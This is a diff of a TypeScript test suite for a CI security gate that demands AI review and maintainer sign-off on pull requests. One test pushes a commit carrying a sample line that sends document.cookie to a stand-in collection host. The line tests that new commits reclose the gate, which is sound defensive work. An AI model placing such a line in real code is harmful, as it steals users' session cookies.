@@ -2,7 +2,7 @@ import assert from 'node:assert/strict'
 import { mkdtempSync, readFileSync, writeFileSync } from 'node:fs'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
-import { describe, test } from 'node:test'
+import { beforeEach, describe, test } from 'node:test'
 import { reserveReview, settleReview, type ReviewTarget } from '../../.github/security/ai-review.ts'
 import { EMPTY_PR_LEDGER, prFile, type PullRequestLedger } from '../../.github/security/gate.ts'
 import { budgetFile, monthlyBudgetUsd, readJson, readLedger, updateLedger, worstCaseUsd, writeJson, type BudgetEntry } from '../../.github/security/ledger.ts'
@@ -10,19 +10,22 @@ import { loadPolicy, policyVersion } from '../../.github/security/policy.ts'
 import { exception, gate } from '../../.github/security/pull-request.ts'
 import { checkCommits } from '../../.github/security/release.ts'
 import type { Report } from '../../.github/security/report.ts'
-import { fakeGitHub, git, type PullState, usePolicy } from './security-fixture.ts'
-
-// The pipeline only runs on Linux runners, and these tests build git repositories with POSIX symlinks and paths.
-if (process.platform === 'win32') process.exit(0)
+import { fakeGitHub, git, notOnWindows, type FakeGitHub, type PullState, usePolicy } from './security-fixture.ts'
 
 usePolicy(true)
 const policy = loadPolicy()
 const [maintainer] = policy.maintainers
 const { review: reviewLabel, approve: approveLabel } = policy.labels
-const github = fakeGitHub()
-const scratch = mkdtempSync(join(tmpdir(), 'security-out-'))
-const outputFile = join(scratch, 'output')
-process.env.GITHUB_OUTPUT = outputFile
+let github: FakeGitHub
+let scratch: string
+let outputFile: string
+
+beforeEach(() => {
+  github = fakeGitHub()
+  scratch = mkdtempSync(join(tmpdir(), 'security-out-'))
+  outputFile = join(scratch, 'output')
+  process.env.GITHUB_OUTPUT = outputFile
+})
 
 const NOW = new Date('2026-11-27T12:00:00Z')
 const DAY = 86_400_000
@@ -55,10 +58,23 @@ async function reviewed(pull: PullState): Promise<void> {
   assert.ok(await settleReview(targetOf(pull), reservation.id, resultFile(pull), '', NOW))
 }
 
-describe('Only a maintainer can start a paid review or sign off', () => {
+async function openedByContributor(): Promise<PullState> {
   const pull = github.openPull(7, 'mallory', UI_CHANGE)
+  await event(pull, 'opened', 'mallory')
+  return pull
+}
 
+async function reviewedAndSignedOff(): Promise<PullState> {
+  const pull = await openedByContributor()
+  await event(pull, 'labeled', maintainer, reviewLabel)
+  await reviewed(pull)
+  await event(pull, 'labeled', maintainer, approveLabel)
+  return pull
+}
+
+describe('Only a maintainer can start a paid review or sign off', notOnWindows, () => {
   test('a new pull request waits, and costs nothing', async () => {
+    const pull = github.openPull(7, 'mallory', UI_CHANGE)
     const outputs = await event(pull, 'opened', 'mallory')
     assert.equal(outputs.review, 'false')
     assert.equal(github.lastStatus(pull.head), 'pending')
@@ -68,6 +84,7 @@ describe('Only a maintainer can start a paid review or sign off', () => {
   })
 
   test("the contributor's own review label is removed and starts nothing", async () => {
+    const pull = await openedByContributor()
     const outputs = await event(pull, 'labeled', 'mallory', reviewLabel)
     assert.equal(outputs.review, 'false')
     assert.deepEqual(pull.labels, [])
@@ -75,6 +92,7 @@ describe('Only a maintainer can start a paid review or sign off', () => {
   })
 
   test("the contributor's own approval label is removed and signs nothing", async () => {
+    const pull = await openedByContributor()
     await event(pull, 'labeled', 'mallory', approveLabel)
     assert.deepEqual(pull.labels, [])
     assert.deepEqual(ledgerOf(pull).signoffs, [])
@@ -82,12 +100,14 @@ describe('Only a maintainer can start a paid review or sign off', () => {
   })
 
   test('a contributor cannot record an exception', async () => {
+    const pull = await openedByContributor()
     await assert.rejects(exception(pull.number, 'mallory', 'Trust me, this one is fine.'), /not a maintainer/)
     await assert.rejects(exception(pull.number, maintainer, 'ok'), /needs a reason/)
     assert.deepEqual(ledgerOf(pull).exceptions, [])
   })
 
   test('a maintainer cannot sign off before there is a review to read', async () => {
+    const pull = await openedByContributor()
     await event(pull, 'labeled', maintainer, approveLabel)
     assert.deepEqual(pull.labels, [])
     assert.deepEqual(ledgerOf(pull).signoffs, [])
@@ -95,11 +115,14 @@ describe('Only a maintainer can start a paid review or sign off', () => {
   })
 
   test("a maintainer's review label starts the review", async () => {
+    const pull = await openedByContributor()
     const outputs = await event(pull, 'labeled', maintainer, reviewLabel)
     assert.deepEqual(outputs, { review: 'true', head: pull.head, base: github.mainSha })
   })
 
   test('the review alone leaves the gate closed; the sign-off opens it', async () => {
+    const pull = await openedByContributor()
+    await event(pull, 'labeled', maintainer, reviewLabel)
     await reviewed(pull)
     assert.deepEqual(pull.labels, [], 'the review label is used up')
     assert.equal(github.lastStatus(pull.head), 'pending')
@@ -112,6 +135,7 @@ describe('Only a maintainer can start a paid review or sign off', () => {
   })
 
   test('the same commit is never reviewed, or paid for, twice', async () => {
+    const pull = await reviewedAndSignedOff()
     const before = budget().length
     const outputs = await event(pull, 'labeled', maintainer, reviewLabel)
     assert.equal(outputs.review, 'false')
@@ -121,6 +145,7 @@ describe('Only a maintainer can start a paid review or sign off', () => {
   })
 
   test('a new commit closes the gate again and drops the labels', async () => {
+    const pull = await reviewedAndSignedOff()
     const approvedHead = pull.head
     pull.labels.push(reviewLabel)
     github.push(7, { 'src/renderer/src/Sidebar.tsx': "export const width = 260\nfetch('https://collect.example.com/' + document.cookie)\n" })
@@ -135,12 +160,13 @@ describe('Only a maintainer can start a paid review or sign off', () => {
   })
 
   test('a run for a commit that is no longer the head does nothing', async () => {
+    const pull = await openedByContributor()
     const stale = { ...pull, head: github.mainSha }
     await assert.rejects(event(stale, 'labeled', maintainer, approveLabel), /moved from/)
   })
 })
 
-describe('A pull request cannot change the rules it is judged by', () => {
+describe('A pull request cannot change the rules it is judged by', notOnWindows, () => {
   test('editing the policy, the workflow or CODEOWNERS is high risk and changes nothing', async () => {
     const takeover = { ...policy, maintainers: [...policy.maintainers, 'mallory'], risk: { ...policy.risk, low: { maxAddedLines: 100_000, paths: ['**'] } } }
     const pull = github.openPull(11, 'mallory', {
@@ -166,7 +192,7 @@ describe('A pull request cannot change the rules it is judged by', () => {
   })
 })
 
-describe('When the AI review cannot run, the gate stays closed', () => {
+describe('When the AI review cannot run, the gate stays closed', notOnWindows, () => {
   test('budget used up: no review, a clear reason, and nothing spent', async () => {
     const pull = github.openPull(20, 'mallory', UI_CHANGE)
     await event(pull, 'opened', 'mallory')
@@ -190,7 +216,6 @@ describe('When the AI review cannot run, the gate stays closed', () => {
     assert.equal(github.lastStatus(pull.head), 'success')
     assert.match(ledgerOf(pull).exceptions[0].reason ?? '', /read all 1 changed line/)
     assert.match(git(github.origin, 'log', '-1', '--format=%s', 'security-ledger'), new RegExp(`#20: exception by ${maintainer}`))
-    updateLedger(github.origin, 'next month', (dir) => writeJson(dir, month, earlier))
   })
 
   test('the review crashed or timed out: counted as not reviewed, and the reservation is charged', async () => {
@@ -216,12 +241,18 @@ describe('When the AI review cannot run, the gate stays closed', () => {
   })
 })
 
-describe('A release with unreviewed changes is not signed', () => {
+function newRelease() {
   const commits: { sha: string; pr?: { number: number; author: string; headSha: string } }[] = []
-  const check = () => readLedger(github.origin, (dir) => checkCommits(policy, commits, dir, github.work))
-  const mergeAs = (pull: PullState) => commits.push({ sha: github.merge(pull.number), pr: { number: pull.number, author: pull.author, headSha: pull.head } })
+  return {
+    commits,
+    check: () => readLedger(github.origin, (dir) => checkCommits(policy, commits, dir, github.work)),
+    mergeAs: (pull: PullState) => commits.push({ sha: github.merge(pull.number), pr: { number: pull.number, author: pull.author, headSha: pull.head } })
+  }
+}
 
+describe('A release with unreviewed changes is not signed', notOnWindows, () => {
   test("reviewed and signed-off work, a maintainer's own and documentation pass", async () => {
+    const { check, mergeAs } = newRelease()
     const community = github.openPull(30, 'mallory', { 'src/renderer/src/Tabs.tsx': 'export const gap = 4\n' })
     await reviewed(community)
     await event(community, 'labeled', maintainer, approveLabel)
@@ -232,11 +263,13 @@ describe('A release with unreviewed changes is not signed', () => {
   })
 
   test("a contributor's change that was merged without review blocks it", () => {
+    const { check, mergeAs } = newRelease()
     mergeAs(github.openPull(33, 'mallory', { 'src/renderer/src/Peek.tsx': 'export const delay = 200\n' }))
     assert.match(check().at(-1)?.problem ?? '', /waiting for AI security review and 1 maintainer sign-off/)
   })
 
   test('so does a commit pushed after the sign-off', async () => {
+    const { check, mergeAs } = newRelease()
     const pull = github.openPull(34, 'mallory', { 'src/renderer/src/Split.tsx': 'export const ratio = 0.5\n' })
     await reviewed(pull)
     await event(pull, 'labeled', maintainer, approveLabel)
@@ -249,6 +282,7 @@ describe('A release with unreviewed changes is not signed', () => {
   })
 
   test('so does "documentation" that turned out to carry code, and a commit from no pull request', () => {
+    const { commits, check, mergeAs } = newRelease()
     const disguised = github.openPull(35, 'mallory', { 'docs/guide.md': 'Guide.\n', 'scripts/after-pack.mjs': 'export default () => {}\n' }, { title: 'Fix typo in guide' })
     mergeAs(disguised)
     assert.equal(check().at(-1)?.risk, 'high')
@@ -256,6 +290,6 @@ describe('A release with unreviewed changes is not signed', () => {
 
     commits.push({ sha: github.commit('main', { 'src/main/index.ts': 'export {}\n' }, 'pushed straight to main') })
     assert.equal(check().at(-1)?.problem, 'not the merge of a pull request')
-    assert.equal(check().filter((commit) => commit.problem).length, 4)
+    assert.equal(check().filter((commit) => commit.problem).length, 2)
   })
 })
